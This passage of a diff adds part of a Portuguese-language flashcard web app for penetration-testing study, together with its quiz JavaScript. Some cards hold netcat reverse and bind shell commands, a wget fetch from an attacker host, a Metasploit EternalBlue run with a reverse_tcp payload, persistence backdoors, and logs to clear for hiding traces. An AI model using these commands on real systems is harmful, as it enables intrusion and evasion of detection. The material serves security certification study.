+  {cat:"09 · Pós-Exp", q:"Ferramentas automatizadas de escalação Linux", a:"<strong>LinPEAS</strong> e <strong>LinEnum</strong> – scripts que verificam todos os vetores de uma vez."},
+  {cat:"09 · Pós-Exp", q:"Técnicas de <strong>persistência</strong> no Linux", a:"• SSH authorized_keys (chave pública em <code>~/.ssh/authorized_keys</code>)<br>• Cron job backdoor (reverse shell periódico)<br>• Web Shell (arquivo PHP/ASP)<br>• Rootkit (esconde processos/arquivos)"},
+  {cat:"09 · Pós-Exp", q:"O que é <strong>Pivoting</strong>?", a:"Usar máquina comprometida como proxy para alcançar redes internas inacessíveis diretamente.<br>Ferramentas: Meterpreter (autoroute), SSHuttle, Chisel, proxychains."},
+  {cat:"09 · Pós-Exp", q:"Comando Meterpreter para pivoting", a:"<code>run autoroute -s 172.16.0.0/24</code>"},
+  {cat:"09 · Pós-Exp", q:"Pivoting via SSH (SOCKS proxy)", a:"<code>ssh -D 9050 user@10.10.10.5</code>"},
+  {cat:"09 · Pós-Exp", q:"Arquivos de log Linux importantes para limpeza de rastros", a:"<code>/var/log/auth.log</code> – autenticação SSH/sudo<br><code>/var/log/syslog</code> – mensagens do sistema<br><code>/var/log/apache2/access.log</code> – HTTP<br><code>/var/log/wtmp</code> – histórico logins (<code>last</code>)<br><code>~/.bash_history</code> – histórico shell"},
+
+  // ─── CAP 10 · FERRAMENTAS ───
+  {cat:"10 · Ferramentas", q:"Netcat: <strong>criar bind shell</strong> (listener)", a:"<code>nc -lvp 4444 -e /bin/bash</code>"},
+  {cat:"10 · Ferramentas", q:"Netcat: <strong>conectar a uma bind shell</strong>", a:"<code>nc &lt;alvo&gt; 4444</code>"},
+  {cat:"10 · Ferramentas", q:"Netcat: <strong>reverse shell</strong> (atacante escuta)", a:"Atacante: <code>nc -lvp 4444</code><br>Alvo conecta: <code>nc &lt;atacante&gt; 4444 -e /bin/bash</code>"},
+  {cat:"10 · Ferramentas", q:"Netcat: <strong>transferir arquivo</strong>", a:"Receptor: <code>nc -lvp 4444 &gt; arquivo.txt</code><br>Emissor: <code>nc &lt;alvo&gt; 4444 &lt; arquivo.txt</code>"},
+  {cat:"10 · Ferramentas", q:"Netcat: <strong>port scan básico</strong>", a:"<code>nc -zv &lt;alvo&gt; 1-1000</code>"},
+  {cat:"10 · Ferramentas", q:"Netcat: <strong>banner grabbing</strong>", a:"<code>nc -v &lt;alvo&gt; 80</code>"},
+  {cat:"10 · Ferramentas", q:"O que o Netcat <strong>não faz</strong>?", a:"Não quebra hashes, não explora vulnerabilidades, não faz scanning avançado, não analisa malware."},
+  {cat:"10 · Ferramentas", q:"Servidor HTTP Python para transferência de arquivos", a:"<code>python3 -m http.server 8080</code><br>No alvo baixar com:<br><code>wget http://&lt;atacante&gt;:8080/exploit.py</code>"},
+  {cat:"10 · Ferramentas", q:"O que é <strong>Service Spoofing / Banner Manipulation</strong>?", a:"Técnica <em>defensiva</em>: administrador configura banner falso para confundir o atacante na fase de reconhecimento. Ex: Linux com Apache mostrando banner de IIS Windows."},
+
+  // ─── CAP 11 · DEFESA ───
+  {cat:"11 · Defesa", q:"Diferença entre <strong>IDS</strong> e <strong>IPS</strong>", a:"<span class='tag'>IDS</span> Detecta e <strong>alerta</strong>. Posicionamento passivo (cópia via SPAN/TAP). Não impacta a rede.<br><span class='tag'>IPS</span> Detecta e <strong>bloqueia</strong> automaticamente. Inline (no caminho do tráfego). Pode adicionar latência."},
+  {cat:"11 · Defesa", q:"Exemplos de IDS e IPS", a:"Snort (modo IDS), Suricata → IDS<br>Snort (modo IPS), Suricata inline → IPS"},
+  {cat:"11 · Defesa", q:"Tipos de firewall: <strong>Packet Filter</strong>", a:"Camadas 3-4. Filtra por IP, porta, protocolo, sem estado."},
+  {cat:"11 · Defesa", q:"Tipos de firewall: <strong>Stateful Inspection</strong>", a:"Camadas 3-4 (com estado). Mantém tabela de conexões ativas; analisa contexto."},
+  {cat:"11 · Defesa", q:"Tipos de firewall: <strong>WAF</strong>", a:"Camada 7 (Aplicação). Inspeciona conteúdo HTTP; detecta SQLi, XSS."},
+  {cat:"11 · Defesa", q:"Tipos de firewall: <strong>NGFW</strong>", a:"Camadas 3-7. Stateful + deep packet inspection + IPS + app control."},
+  {cat:"11 · Defesa", q:"Diferença entre Stateful e Packet Filter", a:"Stateful mantém tabela de estado das conexões. Sabe se pacote pertence a conexão já estabelecida ou nova tentativa."},
+  {cat:"11 · Defesa", q:"O que é <strong>SIEM</strong>?", a:"Security Information and Event Management. Agrega logs de múltiplas fontes (firewalls, IDS, servidores, endpoints), correlaciona eventos e gera alertas.<br>Exemplos: Splunk, Elastic Security, IBM QRadar, Microsoft Sentinel."},
+  {cat:"11 · Defesa", q:"4 princípios do <strong>Hardening Básico</strong>", a:"1. <strong>Menor Privilégio</strong> – permissões mínimas necessárias.<br>2. <strong>Defense in Depth</strong> – múltiplas camadas de segurança.<br>3. <strong>Patch Management</strong> – sistemas atualizados.<br>4. <strong>Segmentação de Rede</strong> – isolar redes sensíveis com VLANs."},
+
+  // ─── REFERÊNCIA RÁPIDA ───
+  {cat:"★ Ref. Rápida", q:"Nmap: <strong>scan completo</strong> de um host", a:"<code>nmap -A 10.10.10.5</code><br>(OS + versão + scripts + traceroute)"},
+  {cat:"★ Ref. Rápida", q:"Metasploit: fluxo EternalBlue completo", a:"<code>msfconsole</code><br><code>search eternalblue</code><br><code>use exploit/windows/smb/ms17_010_eternalblue</code><br><code>set RHOST 10.10.10.5</code><br><code>set LHOST 10.10.1.1</code><br><code>set payload windows/meterpreter/reverse_tcp</code><br><code>exploit</code>"},
+  {cat:"★ Ref. Rápida", q:"Identificar tipo de hash pelo tamanho", a:"32 chars hex → <strong>MD5</strong><br>40 chars hex → <strong>SHA-1</strong><br>64 chars hex → <strong>SHA-256</strong><br>Começa com $2a/$2b/$2y$ → <strong>bcrypt</strong><br>Começa com $6$ → <strong>SHA-512</strong>"},
+  {cat:"★ Ref. Rápida", q:"Linux: encontrar todos os binários SUID", a:"<code>find / -perm -4000 -type f 2>/dev/null</code>"},
+  {cat:"★ Ref. Rápida", q:"Verificar permissões sudo do usuário atual", a:"<code>sudo -l</code>"},
+];
+
+let deck = [...ALL_CARDS];
+let current = 0;
+let flipped = false;
+let scores = {0:0, 1:0, 2:0, 3:0};
+let wrongCards = [];
+let activeCategory = "Todos";
+
+const categories = ["Todos", ...new Set(ALL_CARDS.map(c => c.cat))];
+
+function buildFilterBar() {
+  const bar = document.getElementById("filter-bar");
+  categories.forEach(cat => {
+    const btn = document.createElement("button");
+    btn.className = "cat-btn" + (cat === "Todos" ? " active" : "");
+    btn.textContent = cat;
+    btn.onclick = () => selectCategory(cat);
+    bar.appendChild(btn);
+  });
+}
+
+function selectCategory(cat) {
+  activeCategory = cat;
+  document.querySelectorAll(".cat-btn").forEach(b => b.classList.remove("active"));
+  event.target.classList.add("active");
+  deck = cat === "Todos" ? [...ALL_CARDS] : ALL_CARDS.filter(c => c.cat === cat);
+  shuffle(deck);
+  current = 0;
+  scores = {0:0,1:0,2:0,3:0};
+  wrongCards = [];
+  updateStats();
+  showCard();
+}
+
+function shuffle(arr) {
+  for (let i = arr.length - 1; i > 0; i--) {
+    const j = Math.floor(Math.random() * (i + 1));
+    [arr[i], arr[j]] = [arr[j], arr[i]];
+  }
+}
+
+function showCard() {
+  if (current >= deck.length) { showCompletion(); return; }
+  const card = deck[current];
+  document.getElementById("card-cat").textContent = card.cat;
+  document.getElementById("card-cat-b").textContent = card.cat;
+  document.getElementById("card-q").innerHTML = card.q;
+  document.getElementById("card-a").innerHTML = card.a;
+  document.getElementById("card-scene").classList.remove("flipped");
+  document.getElementById("score-btns").style.display = "none";
+  flipped = false;
+  updateProgress();
+  document.getElementById("completion").style.display = "none";
+  document.querySelector(".card-scene").style.display = "";
+  document.querySelector(".controls").style.display = "";
+  document.getElementById("stats").style.display = "";
+}
+
+function flipCard() {
+  if (current >= deck.length) return;
+  flipped = !flipped;
+  document.getElementById("card-scene").classList.toggle("flipped", flipped);
+  document.getElementById("score-btns").style.display = flipped ? "flex" : "none";
+}
+
+function rate(score) {
+  scores[score]++;
+  if (score === 0 || score === 1) wrongCards.push(deck[current]);
+  current++;
+  updateStats();
+  showCard();
+}
+
+function nextCard() {
+  if (!flipped) { flipCard(); return; }
+  rate(2);
+}
+
+function prevCard() {
+  if (current > 0) { current--; showCard(); }
+}
+
+function shuffleDeck() {
+  shuffle(deck);
+  current = 0;
+  showCard();
+}
+
+function updateProgress() {
+  const pct = deck.length ? (current / deck.length) * 100 : 0;
+  document.getElementById("progress-bar").style.width = pct + "%";
+  document.getElementById("progress-text").textContent = `${current + 1} / ${deck.length}`;
+}
+
+function updateStats() {
+  document.getElementById("stat-wrong").textContent = scores[0];
+  document.getElementById("stat-hard").textContent = scores[1];
+  document.getElementById("stat-good").textContent = scores[2];
+  document.getElementById("stat-easy").textContent = scores[3];
+}
+
+function showCompletion() {
+  document.getElementById("completion").style.display = "flex";
+  document.querySelector(".card-scene").style.display = "none";
+  document.getElementById("score-btns").style.display = "none";
+  document.querySelector(".controls").style.display = "none";
+  const total = scores[0]+scores[1]+scores[2]+scores[3];
+  const pct = total ? Math.round(((scores[2]+scores[3])/total)*100) : 0;
+  document.getElementById("completion-msg").innerHTML =
+    `Você acertou <strong>${scores[2]+scores[3]}</strong> de <strong>${total}</strong> cards (${pct}%).<br>
+     Errei: ${scores[0]} · Difícil: ${scores[1]} · Sabia: ${scores[2]} · Fácil: ${scores[3]}`;
+  document.getElementById("progress-bar").style.width = "100%";
+  document.getElementById("progress-text").textContent = `Completo! ${total} cards`;
+}
+
+function restart() {
+  scores = {0:0,1:0,2:0,3:0};
+  wrongCards = [];
+  shuffle(deck);
+  current = 0;
+  updateStats();
+  showCard();
+}
+
+function restartWrong() {
+  if (!wrongCards.length) { restart(); return; }
+  deck = [...wrongCards];
+  wrongCards = [];
+  scores = {0:0,1:0,2:0,3:0};
+  shuffle(deck);
+  current = 0;
+  updateStats();
+  showCard();
+}
+
+document.addEventListener("keydown", e => {
+  if (e.key === " " || e.key === "Enter") { e.preventDefault(); flipCard(); }
+  else if (e.key === "ArrowRight") { flipped ? rate(2) : nextCard(); }
+  else if (e.key === "ArrowLeft") prevCard();
+  else if (e.key === "1" && flipped) rate(0);
+  else if (e.key === "2" && flipped) rate(1);
+  else if (e.key === "3" && flipped) rate(2);
+  else if (e.key === "4" && flipped) rate(3);
+});
+
+buildFilterBar();
+shuffle(deck);
+showCard();
+</script>
+</body>
+</html>
